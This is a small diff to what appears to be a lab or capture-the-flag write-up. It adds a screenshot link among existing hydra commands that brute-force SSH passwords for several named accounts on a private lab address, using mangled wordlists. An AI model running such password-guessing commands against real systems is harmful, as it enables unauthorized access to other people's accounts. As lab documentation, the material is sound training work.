@@ -106,7 +106,11 @@ frodo's password did not work!
 
 `hydra -l peregrin.took -P pippinMangled1.txt 10.0.5.21 -t 4 ssh`
 
+<img width="672" height="267" alt="image" src="https://github.com/user-attachments/assets/bd405f41-7693-4332-9340-179f465edc5b" />
+
 `hydra -l bilbo.baggins -P bilboMangled1.txt 10.0.5.21 -t 4 ssh`
+
+
 
 `hydra -l frodo.baggins took -P frodoMangled1.txt 10.0.5.21 -t 4 ssh`
 
